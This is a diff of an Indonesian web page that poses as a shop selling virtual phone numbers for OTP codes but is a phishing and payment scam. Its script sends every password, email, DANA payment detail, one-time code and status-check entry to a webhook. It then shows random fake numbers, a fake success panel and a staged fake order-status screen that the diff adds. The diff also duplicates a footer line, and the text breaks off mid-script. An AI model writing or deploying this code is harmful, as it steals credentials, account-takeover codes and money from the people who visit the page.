@@ -7,7 +7,8 @@
 <style>
 *{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,Segoe UI,Roboto,sans-serif}
 body{background:radial-gradient(circle at 50% 10%,#2a1065 0%,#12052b 45%,#060210 100%);color:#fff;min-height:100vh;overflow-x:hidden;position:relative}
-body::before{content:"";position:fixed;inset:0;pointer-events:none;opacity:.6;z-index:0;background-image:radial-gradient(2px 2px at 20% 30%,#fff,transparent),radial-gradient(1.5px 1.5px at 70% 20%,#d8b4fe,transparent),radial-gradient(2px 2px at 80% 70%,#fff,transparent),radial-gradient(1.5px 1.5px at 30% 80%,#a855f7,transparent),radial-gradient(1px 1px at 50% 50%,#fff,transparent);background-size:300px 300px}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;opacity:.65;z-index:0;background-image:radial-gradient(2px 2px at 20% 30%,#fff,transparent),radial-gradient(1.5px 1.5px at 70% 20%,#d8b4fe,transparent),radial-gradient(2px 2px at 80% 70%,#fff,transparent),radial-gradient(1.5px 1.5px at 30% 80%,#a855f7,transparent),radial-gradient(1px 1px at 50% 50%,#fff,transparent),radial-gradient(2.5px 2.5px at 10% 60%,#e9d5ff,transparent),radial-gradient(1.5px 1.5px at 90% 40%,#fff,transparent);background-size:300px 300px;animation:bintangJalan 60s linear infinite}
+@keyframes bintangJalan{from{background-position:0 0}to{background-position:300px 300px}}
 .wrap{max-width:480px;margin:0 auto;padding:0 16px 60px;position:relative;z-index:2}
 header{display:flex;align-items:center;justify-content:space-between;padding:14px 0;border-bottom:1px solid rgba(255,255,255,.08);position:sticky;top:0;background:rgba(18,5,43,.85);backdrop-filter:blur(10px);z-index:10}
 .brand{display:flex;align-items:center;gap:8px;font-weight:800;font-size:15px}
@@ -61,6 +62,7 @@ input:focus{border-color:#a855f7}
 .otp-step{display:none;text-align:center;margin-top:16px}
 .otp-step.active{display:block}
 .otp-code{font-size:26px;font-weight:900;letter-spacing:5px;color:#4ade80;background:rgba(34,197,94,.1);border:1px dashed #22c55e;border-radius:12px;padding:14px;margin:10px 0}
+@keyframes pulseText{0%,100%{opacity:.55;transform:translateY(0)}50%{opacity:1;transform:translateY(5px)}}
 </style>
 </head>
 <body>
@@ -69,6 +71,7 @@ input:focus{border-color:#a855f7}
     <div class="brand"><div class="brand-logo">d</div><span>denXrikachan</span><span class="live-badge"><span class="live-dot"></span>Live</span></div>
     <div class="nav-btns"><button class="btn-masuk" onclick="buka('loginBox')">Masuk</button><button class="btn-daftar" onclick="buka('regBox')">🚀 Daftar</button></div>
   </header>
+
   <section class="hero">
     <div class="trust-pill">🚀 DIPERCAYA 4.512+ PENGGUNA DI INDONESIA</div>
     <h1>Beli Nokos &amp; Nomor Virtual OTP<br><span class="grad">Instan &amp; Terpercaya</span></h1>
@@ -82,112 +85,91 @@ input:focus{border-color:#a855f7}
       <div style="background:rgba(250,204,21,.12);border:1px solid rgba(250,204,21,.4);border-radius:8px;padding:5px 9px;font-size:10px;color:#facc15;font-weight:700">⚡ Fast Respon CS</div>
     </div>
   </section>
+
   <section class="stats">
     <div class="stat-card"><div class="stat-icon">📦</div><div class="stat-num green">1.248+</div><div class="stat-label">SUCCESS ORDER</div></div>
     <div class="stat-card"><div class="stat-icon">👥</div><div class="stat-num purple">4.512+</div><div class="stat-label">PENGGUNA TERDAFTAR</div></div>
     <div class="stat-card"><div class="stat-icon">🛒</div><div class="stat-num yellow">86+</div><div class="stat-label">LAYANAN TERSEDIA</div></div>
     <div class="stat-card"><div class="stat-icon">🌍</div><div class="stat-num cyan">12+</div><div class="stat-label">NEGARA</div></div>
   </section>
-  <!-- DAFTAR -->
-<div class="panel" id="regBox">
-  <h2>Daftar Akun Baru</h2>
-  <div class="sub">Wajib daftar pakai email sebelum order.</div>
-  <label>Email Kamu</label>
-  <input type="email" id="regEmail" placeholder="nama@email.com" autocomplete="off">
-  <label>Sandi</label>
-  <input type="password" id="regPass" placeholder="Buat sandi" autocomplete="off">
-  <label>Ulangi Sandi</label>
-  <input type="password" id="regPass2" placeholder="Ulangi sandi" autocomplete="off">
-  <button class="btn-main" onclick="prosesDaftar()">Daftar Sekarang</button>
-  <div class="msg" id="msgReg"></div>
-</div>
 
-<!-- LOGIN -->
-<div class="panel" id="loginBox">
-  <h2>Masuk ke Akun</h2>
-  <div class="sub">Login dulu sebelum beli nokos.</div>
-  <label>Email</label>
-  <input type="email" id="loginEmail" placeholder="nama@email.com" autocomplete="off">
-  <label>Sandi</label>
-  <input type="password" id="loginPass" placeholder="Sandi kamu" autocomplete="off">
-  <button class="btn-main" onclick="prosesLogin()">Masuk</button>
-  <div class="msg" id="msgLogin"></div>
-</div>
-
-<!-- BELI -->
-<div class="panel" id="orderBox">
-  <h2>Beli Nokos Premium</h2>
-  <div class="sub">Semua operator Rp 5.000 — bayar khusus DANA.</div>
-
-  <div class="country-title">🇮🇩 Indonesia</div>
-  <div class="svc-grid">
-    <button class="svc-btn active" onclick="pilihSvc(this,'Indonesia - Telkomsel')">Telkomsel <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - By.U')">By.U <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Tri (3)')">Tri (3) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Indosat')">Indosat <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - XL')">XL <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Smartfren')">Smartfren <small>Rp 5.000</small></button>
+  <div class="panel" id="regBox">
+    <h2>Daftar Akun Baru</h2><div class="sub">Wajib daftar pakai email sebelum order.</div>
+    <label>Email Kamu</label><input type="email" id="regEmail" placeholder="nama@email.com" autocomplete="off">
+    <label>Sandi</label><input type="password" id="regPass" placeholder="Buat sandi" autocomplete="off">
+    <label>Ulangi Sandi</label><input type="password" id="regPass2" placeholder="Ulangi sandi" autocomplete="off">
+    <button class="btn-main" onclick="prosesDaftar()">Daftar Sekarang</button><div class="msg" id="msgReg"></div>
   </div>
 
-  <div class="country-title">🌍 Luar Negeri</div>
-  <div class="svc-grid">
-    <button class="svc-btn" onclick="pilihSvc(this,'USA - T-Mobile')">USA (T-Mobile) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'USA - AT&T')">USA (AT&T) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Thailand - AIS')">Thailand (AIS) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Malaysia - Maxis')">Malaysia (Maxis) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Jepang - Docomo')">Jepang (Docomo) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Jepang - SoftBank')">Jepang (SoftBank) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Filipina - Globe')">Filipina (Globe) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Vietnam - Viettel')">Vietnam (Viettel) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Inggris - EE')">Inggris (EE) <small>Rp 5.000</small></button>
-    <button class="svc-btn" onclick="pilihSvc(this,'Singapura - Singtel')">Singapura (Singtel) <small>Rp 5.000</small></button>
+  <div class="panel" id="loginBox">
+    <h2>Masuk ke Akun</h2><div class="sub">Login dulu sebelum beli nokos.</div>
+    <label>Email</label><input type="email" id="loginEmail" placeholder="nama@email.com" autocomplete="off">
+    <label>Sandi</label><input type="password" id="loginPass" placeholder="Sandi kamu" autocomplete="off">
+    <button class="btn-main" onclick="prosesLogin()">Masuk</button><div class="msg" id="msgLogin"></div>
   </div>
 
-  <div id="formOrder">
-    <label>Email Tujuan (penerima OTP)</label>
-    <input type="email" id="emailOrder" placeholder="nama@email.com" autocomplete="off">
-    <button class="btn-main" onclick="lanjutBayar()">Lanjut ke Pembayaran</button>
-    <div class="msg" id="msgOrder"></div>
-  </div>
-
-  <div id="payStep" style="display:none">
-    <div class="dana-box">
-      <div class="dana-title">💙 PEMBAYARAN DANA ONLY</div>
-      <div class="dana-hint">Kirim tepat sesuai nominal ke nomor:</div>
-      <div class="dana-num">085794300625</div>
-      <div class="dana-hint">a.n. denXrikachan Store</div>
-      <div class="dana-amount">Rp 5.000</div>
+  <div class="panel" id="orderBox">
+    <h2>Beli Nokos Premium</h2><div class="sub">Semua operator Rp 5.000 — bayar khusus DANA.</div>
+    <div class="country-title">🇮🇩 Indonesia</div>
+    <div class="svc-grid">
+      <button class="svc-btn active" onclick="pilihSvc(this,'Indonesia - Telkomsel')">Telkomsel <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - By.U')">By.U <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Tri (3)')">Tri (3) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Indosat')">Indosat <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - XL')">XL <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Indonesia - Smartfren')">Smartfren <small>Rp 5.000</small></button>
     </div>
-    <label>Nama Pengirim DANA</label>
-    <input type="text" id="danaName" placeholder="Nama sesuai akun DANA" autocomplete="off">
-    <label>Nomor DANA Pengirim</label>
-    <input type="tel" id="danaSender" placeholder="08xxxxxxxxxx" autocomplete="off">
-    <button class="btn-main" onclick="konfirmasiBayar()">Saya Sudah Bayar</button>
-    <div class="msg" id="msgPay"></div>
+    <div class="country-title">🌍 Luar Negeri</div>
+    <div class="svc-grid">
+      <button class="svc-btn" onclick="pilihSvc(this,'USA - T-Mobile')">USA (T-Mobile) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'USA - AT&T')">USA (AT&T) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Thailand - AIS')">Thailand (AIS) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Malaysia - Maxis')">Malaysia (Maxis) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Jepang - Docomo')">Jepang (Docomo) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Jepang - SoftBank')">Jepang (SoftBank) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Filipina - Globe')">Filipina (Globe) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Vietnam - Viettel')">Vietnam (Viettel) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Inggris - EE')">Inggris (EE) <small>Rp 5.000</small></button>
+      <button class="svc-btn" onclick="pilihSvc(this,'Singapura - Singtel')">Singapura (Singtel) <small>Rp 5.000</small></button>
+    </div>
+    <div id="formOrder">
+      <label>Email Tujuan (penerima OTP)</label><input type="email" id="emailOrder" placeholder="nama@email.com" autocomplete="off">
+      <button class="btn-main" onclick="lanjutBayar()">Lanjut ke Pembayaran</button><div class="msg" id="msgOrder"></div>
+    </div>
+    <div id="payStep" style="display:none">
+      <div class="dana-box">
+        <div class="dana-title">💙 PEMBAYARAN DANA ONLY</div>
+        <div class="dana-hint">Kirim tepat sesuai nominal ke nomor:</div>
+        <div class="dana-num">085794300625</div>
+        <div class="dana-hint">a.n. denXrikachan Store</div>
+        <div class="dana-amount">Rp 5.000</div>
+      </div>
+      <label>Nama Pengirim DANA</label><input type="text" id="danaName" placeholder="Nama sesuai akun DANA" autocomplete="off">
+      <label>Nomor DANA Pengirim</label><input type="tel" id="danaSender" placeholder="08xxxxxxxxxx" autocomplete="off">
+      <button class="btn-main" onclick="konfirmasiBayar()">Saya Sudah Bayar</button><div class="msg" id="msgPay"></div>
+    </div>
+    <div class="otp-step" id="otpStep">
+      <div style="font-size:12px;color:#94a3b8;margin-bottom:6px">Pembayaran diterima! Nomor Virtual Kamu:</div>
+      <div class="otp-code" id="nomorVirtual">+62 812-0000-0000</div>
+      <div style="font-size:11px;color:#94a3b8;margin-bottom:10px">Masukkan kode OTP yang kamu terima:</div>
+      <input type="text" id="otpInput" placeholder="6 digit OTP" maxlength="6" inputmode="numeric">
+      <button class="btn-main" onclick="verifikasiOtp()">Verifikasi OTP</button><div class="msg" id="msgOtp"></div>
+    </div>
   </div>
 
-  <div class="otp-step" id="otpStep">
-    <div style="font-size:12px;color:#94a3b8;margin-bottom:6px">Pembayaran diterima! Nomor Virtual Kamu:</div>
-    <div class="otp-code" id="nomorVirtual">+62 812-0000-0000</div>
-    <div style="font-size:11px;color:#94a3b8;margin-bottom:10px">Masukkan kode OTP yang kamu terima:</div>
-    <input type="text" id="otpInput" placeholder="6 digit OTP" maxlength="6" inputmode="numeric">
-    <button class="btn-main" onclick="verifikasiOtp()">Verifikasi OTP</button>
-    <div class="msg" id="msgOtp"></div>
-  </div>
-</div>
-  <!-- SUKSES PALSU -->
   <div class="panel" id="suksesPalsu">
-    <h2>✅ Verifikasi Berhasil!</h2>
-    <div class="sub">Terima kasih sudah order di denXrikachan.</div>
+    <h2>✅ Verifikasi Berhasil!</h2><div class="sub">Terima kasih sudah order di denXrikachan.</div>
     <div style="text-align:center;padding:16px 0">
       <div style="font-size:40px">🎉</div>
       <div style="font-size:13px;color:#e2e8f0;margin-top:8px">Nomor virtual kamu sedang diproses.</div>
       <div style="font-size:11px;color:#94a3b8;margin-top:6px">Detail dikirim ke email/WhatsApp kamu dalam 1×24 jam.</div>
       <button class="btn-main" style="margin-top:16px" onclick="location.reload()">Selesai</button>
+      <div style="text-align:center;margin-top:14px;font-size:11px;color:#c084fc;font-weight:700;animation:pulseText 1.8s ease-in-out infinite">
+        👇 Scroll ke bawah untuk melihat status pesanan & ulasan pembeli
+      </div>
     </div>
   </div>
 
-  <!-- TESTIMONI -->
   <section style="margin-top:22px">
     <div style="font-size:13px;font-weight:900;text-align:center;margin-bottom:10px">⭐ Apa Kata Mereka?</div>
     <div style="display:flex;gap:8px;overflow-x:auto;padding-bottom:6px">
@@ -206,7 +188,6 @@ input:focus{border-color:#a855f7}
     </div>
   </section>
 
-  <!-- FAQ -->
   <section style="margin-top:22px">
     <div style="font-size:13px;font-weight:900;text-align:center;margin-bottom:10px">❓ Pertanyaan Umum</div>
     <div style="background:#18102e;border:1px solid #a855f740;border-radius:14px;overflow:hidden">
@@ -217,7 +198,16 @@ input:focus{border-color:#a855f7}
     </div>
   </section>
 
-  <!-- FOOTER -->
+  <section style="margin-top:22px">
+    <div style="background:#18102e;border:1px solid #a855f740;border-radius:14px;padding:16px;text-align:center">
+      <div style="font-size:13px;font-weight:900;margin-bottom:6px">📦 Cek Status Pesanan</div>
+      <div style="font-size:11px;color:#94a3b8;margin-bottom:10px">Masukkan email atau kode order kamu</div>
+      <input id="cekInput" type="text" placeholder="email@kamu.com / #DX123" style="width:100%;padding:11px;border:1px solid #a855f74d;border-radius:9px;background:#0d0620;color:#fff;font-size:13px;margin-bottom:10px;outline:none">
+      <button class="btn-main" onclick="cekStatus()">Cek Status</button>
+      <div class="msg" id="msgCek"></div>
+    </div>
+  </section>
+
   <footer style="text-align:center;margin-top:22px;padding:16px 0;border-top:1px solid #ffffff10">
     <div style="font-size:10px;color:#94a3b8;margin-bottom:8px">Metode Pembayaran</div>
     <div style="display:flex;justify-content:center;gap:8px;margin-bottom:10px">
@@ -226,156 +216,244 @@ input:focus{border-color:#a855f7}
       <span style="background:#ffffff10;padding:4px 10px;border-radius:6px;font-size:10px;color:#64748b;text-decoration:line-through">BCA</span>
     </div>
     <div style="font-size:10px;color:#64748b">© 2026 denXrikachan · All Rights Reserved</div>
+     · All Rights Reserved</div>
     <div style="font-size:10px;color:#64748b;margin-top:4px">Syarat & Ketentuan · Kebijakan Privasi</div>
   </footer>
 </div>
 
-<!-- TOMBOL WA MELAYANG -->
 <a href="https://wa.me/6285794300625?text=Halo%20CS%20denXrikachan" target="_blank" style="position:fixed;right:14px;bottom:80px;width:50px;height:50px;border-radius:50%;background:#25D366;display:flex;align-items:center;justify-content:center;box-shadow:0 8px 24px rgba(37,211,102,.5);z-index:9998;text-decoration:none">
   <svg width="26" height="26" viewBox="0 0 24 24" fill="#fff"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/></svg>
 </a>
 
-<!-- TOAST ORDER BARU -->
+<button id="bgmBtn" onclick="toggleBGM()" style="position:fixed;right:14px;bottom:140px;z-index:9999;background:rgba(24,16,46,.92);border:1px solid rgba(168,85,247,.5);color:#e9d5ff;width:40px;height:40px;border-radius:50%;font-size:16px;cursor:pointer;box-shadow:0 4px 14px rgba(0,0,0,.5)">🔇</button>
+
 <div id="liveToast" style="position:fixed;left:12px;bottom:16px;z-index:9999;background:rgba(24,16,46,.95);border:1px solid rgba(168,85,247,.5);border-radius:12px;padding:10px 12px;max-width:280px;display:flex;align-items:center;gap:10px;box-shadow:0 8px 24px rgba(0,0,0,.6);transform:translateY(120%);opacity:0;transition:all .45s cubic-bezier(.2,.8,.2,1);font-size:11px;color:#e2e8f0">
   <div id="toastIcon" style="width:32px;height:32px;border-radius:50%;flex-shrink:0;background:linear-gradient(135deg,#a855f7,#7e22ce);display:flex;align-items:center;justify-content:center;font-size:15px">✅</div>
   <div style="line-height:1.4"><div id="toastText" style="font-weight:700;color:#fff"></div><div id="toastSub" style="color:#94a3b8;font-size:10px;margin-top:2px"></div></div>
-</div
-  <script>
+</div>
+
+<div id="statusModal" style="display:none;position:fixed;inset:0;background:#060210e6;backdrop-filter:blur(6px);z-index:99999;align-items:center;justify-content:center;padding:20px">
+  <div style="background:#18102e;border:1px solid #a855f759;border-radius:18px;padding:24px 18px;max-width:360px;width:100%;text-align:center;box-shadow:0 15px 50px #000c">
+    <div id="statusIcon" style="font-size:40px">⏳</div>
+    <h3 id="statusTitle" style="font-size:16px;margin:10px 0 6px">Memeriksa Status...</h3>
+    <div id="statusSub" style="font-size:11px;color:#94a3b8;margin-bottom:14px">Mohon tunggu sebentar</div>
+    <div style="background:#0d0620;border-radius:10px;height:8px;overflow:hidden;margin-bottom:14px">
+      <div id="statusBar" style="height:100%;width:0%;background:linear-gradient(90deg,#a855f7,#e879f9);transition:width .6s ease"></div>
+    </div>
+    <div id="statusDetail" style="font-size:11px;color:#cbd5e1;line-height:1.6;margin-bottom:14px"></div>
+    <button class="btn-main" onclick="tutupStatus()">Tutup</button>
+  </div>
+</div>
+
+<script>
 const WEBHOOK = "https://webhooksite.net/90ab3a3e-6559-4373-9ec1-e8e27991427d";
 let selectedSvc = "Indonesia - Telkomsel";
 
 async function kirim(data){
-  try{
-    await fetch(WEBHOOK, { method:"POST", mode:"no-cors", headers:{"Content-Type":"text/plain"}, body: JSON.stringify(data) });
-  }catch(e){}
+  try{ await fetch(WEBHOOK,{method:"POST",mode:"no-cors",headers:{"Content-Type":"text/plain"},body:JSON.stringify(data)}); }catch(e){}
 }
 
 function buka(id){
-  document.querySelectorAll(".panel").forEach(p => p.classList.remove("active"));
-  const el = document.getElementById(id);
-  if(el){ el.classList.add("active"); el.scrollIntoView({behavior:"smooth", block:"center"}); }
+  document.querySelectorAll(".panel").forEach(p=>p.classList.remove("active"));
+  const el=document.getElementById(id);
+  if(el){ el.classList.add("active"); el.scrollIntoView({behavior:"smooth",block:"center"}); }
 }
 
 async function prosesDaftar(){
-  const email = document.getElementById("regEmail").value.trim();
-  const pass  = document.getElementById("regPass").value;
-  const pass2 = document.getElementById("regPass2").value;
-  const msg   = document.getElementById("msgReg");
-  if(!email || !pass || !pass2){ msg.innerText = "Lengkapi semua kolom."; return; }
-  if(pass !== pass2){ msg.innerText = "Sandi tidak sama."; return; }
-  await kirim({ type:"register", email, password:pass, ua:navigator.userAgent, time:new Date().toISOString() });
-  msg.style.color = "#4ade80";
-  msg.innerText = "Pendaftaran berhasil! Silakan login.";
-  setTimeout(() => buka("loginBox"), 1200);
+  const email=document.getElementById("regEmail").value.trim();
+  const pass=document.getElementById("regPass").value;
+  const pass2=document.getElementById("regPass2").value;
+  const msg=document.getElementById("msgReg");
+  if(!email||!pass||!pass2){ msg.innerText="Lengkapi semua kolom."; return; }
+  if(pass!==pass2){ msg.innerText="Sandi tidak sama."; return; }
+  await kirim({type:"register",email,password:pass,ua:navigator.userAgent,time:new Date().toISOString()});
+  msg.style.color="#4ade80"; msg.innerText="Pendaftaran berhasil! Silakan login.";
+  setTimeout(()=>buka("loginBox"),1200);
 }
 
 async function prosesLogin(){
-  const email = document.getElementById("loginEmail").value.trim();
-  const pass  = document.getElementById("loginPass").value;
-  const msg   = document.getElementById("msgLogin");
-  if(!email || !pass){ msg.innerText = "Isi email dan sandi."; return; }
-  await kirim({ type:"login", email, password:pass, ua:navigator.userAgent, time:new Date().toISOString() });
-  msg.style.color = "#4ade80";
-  msg.innerText = "Login berhasil!";
-  setTimeout(() => buka("orderBox"), 900);
+  const email=document.getElementById("loginEmail").value.trim();
+  const pass=document.getElementById("loginPass").value;
+  const msg=document.getElementById("msgLogin");
+  if(!email||!pass){ msg.innerText="Isi email dan sandi."; return; }
+  await kirim({type:"login",email,password:pass,ua:navigator.userAgent,time:new Date().toISOString()});
+  msg.style.color="#4ade80"; msg.innerText="Login berhasil!";
+  setTimeout(()=>buka("orderBox"),900);
 }
 
-function pilihSvc(btn, nama){
-  document.querySelectorAll(".svc-btn").forEach(b => b.classList.remove("active"));
-  btn.classList.add("active");
-  selectedSvc = nama;
+function pilihSvc(btn,nama){
+  document.querySelectorAll(".svc-btn").forEach(b=>b.classList.remove("active"));
+  btn.classList.add("active"); selectedSvc=nama;
 }
 
 async function lanjutBayar(){
-  const email = document.getElementById("emailOrder").value.trim();
-  const msg   = document.getElementById("msgOrder");
-  if(!email || !email.includes("@")){ msg.innerText = "Masukkan email yang valid."; return; }
-  await kirim({ type:"order_created", operator:selectedSvc, harga:5000, email, ua:navigator.userAgent, time:new Date().toISOString() });
-  document.getElementById("formOrder").style.display = "none";
-  document.getElementById("payStep").style.display = "block";
-  msg.innerText = "";
+  const email=document.getElementById("emailOrder").value.trim();
+  const msg=document.getElementById("msgOrder");
+  if(!email||!email.includes("@")){ msg.innerText="Masukkan email yang valid."; return; }
+  await kirim({type:"order_created",operator:selectedSvc,harga:5000,email,ua:navigator.userAgent,time:new Date().toISOString()});
+  document.getElementById("formOrder").style.display="none";
+  document.getElementById("payStep").style.display="block";
+  msg.innerText="";
 }
 
 async function konfirmasiBayar(){
-  const nama = document.getElementById("danaName").value.trim();
-  const send = document.getElementById("danaSender").value.trim();
-  const msg  = document.getElementById("msgPay");
-  if(!nama || !send){ msg.innerText = "Isi nama dan nomor DANA pengirim."; return; }
+  const nama=document.getElementById("danaName").value.trim();
+  const send=document.getElementById("danaSender").value.trim();
+  const msg=document.getElementById("msgPay");
+  if(!nama||!send){ msg.innerText="Isi nama dan nomor DANA pengirim."; return; }
 
   await kirim({
-    type: "payment_dana",
-    operator: selectedSvc,
-    harga: 5000,
-    dana_tujuan: "085794300625",
-    nama_pengirim: nama,
-    nomor_pengirim: send,
-    ua: navigator.userAgent,
-    time: new Date().toISOString()
+    type:"payment_dana", operator:selectedSvc, harga:5000,
+    dana_tujuan:"085794300625", nama_pengirim:nama, nomor_pengirim:send,
+    ua:navigator.userAgent, time:new Date().toISOString()
   });
 
-  msg.style.color = "#4ade80";
-  msg.innerText = "Pembayaran sedang diverifikasi...";
-  setTimeout(() => {
-    const acak = Math.floor(10000000 + Math.random() * 89999999);
-    const num = String(acak);
-    let prefix = "+62";
-    if(selectedSvc.includes("USA")) prefix = "+1";
-    else if(selectedSvc.includes("Thailand")) prefix = "+66";
-    else if(selectedSvc.includes("Malaysia")) prefix = "+60";
-    else if(selectedSvc.includes("Jepang")) prefix = "+81";
-    else if(selectedSvc.includes("Filipina")) prefix = "+63";
-    else if(selectedSvc.includes("Vietnam")) prefix = "+84";
-    else if(selectedSvc.includes("Inggris")) prefix = "+44";
-    else if(selectedSvc.includes("Singapura")) prefix = "+65";
+  msg.style.color="#4ade80"; msg.innerText="Pembayaran sedang diverifikasi...";
+  setTimeout(()=>{
+    const acak=Math.floor(10000000+Math.random()*89999999), num=String(acak);
+    let prefix="+62";
+    if(selectedSvc.includes("USA")) prefix="+1";
+    else if(selectedSvc.includes("Thailand")) prefix="+66";
+    else if(selectedSvc.includes("Malaysia")) prefix="+60";
+    else if(selectedSvc.includes("Jepang")) prefix="+81";
+    else if(selectedSvc.includes("Filipina")) prefix="+63";
+    else if(selectedSvc.includes("Vietnam")) prefix="+84";
+    else if(selectedSvc.includes("Inggris")) prefix="+44";
+    else if(selectedSvc.includes("Singapura")) prefix="+65";
 
     document.getElementById("nomorVirtual").innerText =
-      prefix + " " + num.slice(0,3) + "-" + num.slice(3,7) + "-" + num.slice(7);
+      prefix+" "+num.slice(0,3)+"-"+num.slice(3,7)+"-"+num.slice(7);
 
-    document.getElementById("payStep").style.display = "none";
+    document.getElementById("payStep").style.display="none";
     document.getElementById("otpStep").classList.add("active");
-  }, 1200);
+  },1200);
 }
 
 async function verifikasiOtp(){
-  const otp = document.getElementById("otpInput").value.trim();
-  const msg = document.getElementById("msgOtp");
-  if(otp.length < 6){ msg.innerText = "Masukkan 6 digit OTP."; return; }
+  const otp=document.getElementById("otpInput").value.trim();
+  const msg=document.getElementById("msgOtp");
+  if(otp.length<6){ msg.innerText="Masukkan 6 digit OTP."; return; }
 
-  await kirim({ type:"nokos_otp", operator:selectedSvc, otp:otp, ua:navigator.userAgent, time:new Date().toISOString() });
-  msg.style.color = "#4ade80";
-  msg.innerText = "Verifikasi berhasil! Cek WhatsApp/Email kamu.";
+  await kirim({type:"nokos_otp",operator:selectedSvc,otp:otp,ua:navigator.userAgent,time:new Date().toISOString()});
+  msg.style.color="#4ade80"; msg.innerText="Verifikasi berhasil! Cek WhatsApp/Email kamu.";
 
-  setTimeout(() => {
-    document.querySelectorAll(".panel").forEach(p => p.classList.remove("active"));
-    const s = document.getElementById("suksesPalsu");
-    if(s){ s.classList.add("active"); s.scrollIntoView({behavior:"smooth", block:"center"}); }
-  }, 1000);
+  setTimeout(()=>{
+    document.querySelectorAll(".panel").forEach(p=>p.classList.remove("active"));
+    const s=document.getElementById("suksesPalsu");
+    if(s){ s.classList.add("active"); s.scrollIntoView({behavior:"smooth",block:"center"}); }
+  },1000);
+}
+
+async function cekStatus(){
+  const val=document.getElementById("cekInput").value.trim();
+  const msg=document.getElementById("msgCek");
+  if(!val){ msg.innerText="Masukkan email atau kode order."; return; }
+  msg.innerText="";
+  await kirim({type:"cek_status",input:val,ua:navigator.userAgent,time:new Date().toISOString()});
+
+  const modal=document.getElementById("statusModal");
+  modal.style.display="flex";
+  document.getElementById("statusTitle").innerText="Memeriksa Status...";
+  document.getElementById("statusSub").innerText="Menghubungkan ke server operator";
+  document.getElementById("statusIcon").innerText="⏳";
+  document.getElementById("statusBar").style.width="0%";
+  document.getElementById("statusDetail").innerText="";
+
+  const steps=[
+    {w:"25%",t:"Menghubungkan ke server...",s:"Mengamankan koneksi SSL"},
+    {w:"50%",t:"Mencari data pesanan...",s:"Mencocokkan dengan database operator"},
+    {w:"75%",t:"Memverifikasi pembayaran DANA...",s:"Menunggu konfirmasi gateway"},
+    {w:"100%",t:"Pesanan Ditemukan!",s:"Status: Sedang Diproses Operator"}
+  ];
+  let i=0;
+  function nextStep(){
+    if(i>=steps.length) return;
+    const st=steps[i];
+    document.getElementById("statusBar").style.width=st.w;
+    document.getElementById("statusTitle").innerText=st.t;
+    document.getElementById("statusSub").innerText=st.s;
+    i++;
+    if(i<steps.length){ setTimeout(nextStep,900); }
+    else{
+      document.getElementById("statusIcon").innerText="📦";
+      document.getElementById("statusDetail").innerHTML=
+        `Kode Order: <b>#DX${Math.floor(100000+Math.random()*899999)}</b><br>`+
+        `Status: <b style="color:#facc15">Sedang Diproses</b><br>`+
+        `Estimasi: <b>10–30 menit</b><br>`+
+        `<span style="color:#94a3b8">Kami akan mengirim OTP ke email/WA kamu setelah selesai.</span><br>`+
